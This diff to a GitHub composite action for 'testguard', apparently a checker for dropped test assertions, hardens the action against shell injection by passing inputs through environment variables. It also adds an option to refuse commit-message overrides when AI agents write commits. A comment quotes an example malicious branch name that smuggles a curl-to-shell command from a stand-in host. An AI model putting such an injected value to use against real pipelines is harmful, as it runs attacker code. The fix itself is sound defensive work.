@@ -10,16 +10,30 @@ inputs:
   head:
     description: Head ref
     default: HEAD
+  allow-trailer:
+    description: "Accept 'testguard: allow' in a commit message. Set to false when AI agents write the commits"
+    default: "true"
   args:
     description: Extra arguments for testguard (e.g. --max-assert-drop 1)
     default: ""
 runs:
   using: composite
   steps:
-    - uses: actions/setup-python@v5
+    - uses: actions/setup-python@v6
       with:
         python-version: "3.12"
     - shell: bash
-      run: pip install --quiet "${{ github.action_path }}"
+      env:
+        ACTION_PATH: ${{ github.action_path }}
+      run: pip install --quiet "$ACTION_PATH"
     - shell: bash
-      run: testguard --base "${{ inputs.base }}" --head "${{ inputs.head }}" ${{ inputs.args }}
+      # inputs arrive as environment variables, never pasted into the script: branch names are chosen by
+      # whoever opens the pull request, and a name like `x";curl evil.sh|sh;"` would otherwise run
+      env:
+        BASE: ${{ inputs.base }}
+        HEAD: ${{ inputs.head }}
+        ALLOW_TRAILER: ${{ inputs.allow-trailer }}
+        ARGS: ${{ inputs.args }}
+      run: |
+        if [ "$ALLOW_TRAILER" = false ]; then ARGS="$ARGS --no-trailer"; fi
+        testguard --base "$BASE" --head "$HEAD" $ARGS
